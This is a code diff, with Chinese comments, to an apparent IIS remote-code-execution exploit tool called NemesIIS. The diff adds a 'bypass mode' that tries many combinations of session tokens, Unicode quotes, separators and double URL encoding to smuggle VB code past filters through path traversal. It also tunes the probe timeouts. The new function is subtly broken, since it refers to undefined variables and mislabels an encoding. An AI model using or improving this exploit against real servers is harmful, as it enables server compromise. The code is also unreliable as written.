@@ -44,8 +44,9 @@ import platform
 # 常量
 # ============================================================================
 U2028 = "\u2028"          # LINE SEPARATOR，充当换行
-LQ = "\u201c"             # 左弯引号，VB 字符串定界符
-RQ = "\u201d"             # 右弯引号
+LS = "\u2028"          # LINE SEPARATOR，用于 bypass 模式
+LQ = "\u201c"          # 左弯引号，VB 字符串定界符
+RQ = "\u201d"          # 右弯引号
 
 CMD_HEADER = "X-C"
 TOKEN_HEADER = "X-NT"
@@ -189,8 +190,34 @@ MARKER_LINES_WITH_ERR = [
 ]
 
 # ============================================================================
-# 工具函数
+# Bypass 模式：iisniper 风格多 token/quote/separator 组合尝试
 # ============================================================================
+TOKENS = ["(X(A))", "(S(A))", "(F(A))", "(A(A))"]
+QUOTES = [LQ, RQ, "%u201d"]  # U+201C, U+201D, U+FF02
+SEPS = [LS, "%u2029"]  # LINE SEPARATOR, PARAGRAPH SEPARATOR
+DOUBLES = [False, True]  # 双重 URL 编码
+
+def build_path_universal_multi(vb_lines, query, nonce, dots=TRAV, max_segment=PATH_LIMIT, technique="universal"):
+    """构造带多组合尝试的路径（bypass 模式）"""
+    for q in QUOTES:
+        for s in SEPS:
+            for dbl in DOUBLES:
+                lines = ["\"" + q + ",1)" + s, "#If P=0", "End Sub", "Shared Sub New"]
+                lines += vb_lines
+                lines += ["End Sub", "Sub R(__ctrl)", "#Const P=1", "#EndIf", s + "'" + nonce]
+                payload = s.join(lines)
+                check_segment(payload)
+                enc_payload = pct(payload)
+                components = target_rel.split("/")
+                pathinfo_depth = 1 + dots + len(components) + 1
+                path = (
+                    "/(X(A))/" + pct(segment)
+                    + "/..." * dots + "/" + target_rel
+                    + "/" + "s" * PAD + "/..?" + "\\.." * pathinfo_depth
+                    + "?" + query
+                )
+                yield path
+
 def enc(text):
     out = []
     for ch in text:
@@ -485,7 +512,7 @@ class NemesIIS:
             self.target_file = f
             nonce = "%08x" % random.randint(0, 0xffffffff)
             try:
-                status, _b, headers = self.send(self.build_universal(MARKER_LINES_DUAL, "x", nonce), timeout=None, proxy=self.proxy)
+                status, _b, headers = self.send(self.build_universal(MARKER_LINES_DUAL, "x", nonce), timeout=3, proxy=self.proxy)
             except Exception:
                 continue
             # 双标记检测：X-Marker 头 + Body 中的 NEMESIIS-RCE:<token>:<hostname>
@@ -507,7 +534,7 @@ class NemesIIS:
         """探测已存在的 VB 页面，返回找到的第一个"""
         for page in PAGE_PROBE_PATHS:
             try:
-                status, body, hdrs = self.send(page)
+                status, body, hdrs = self.send(page, timeout=2, proxy=self.proxy)
                 if status == 200:
                     return page
             except OSError:
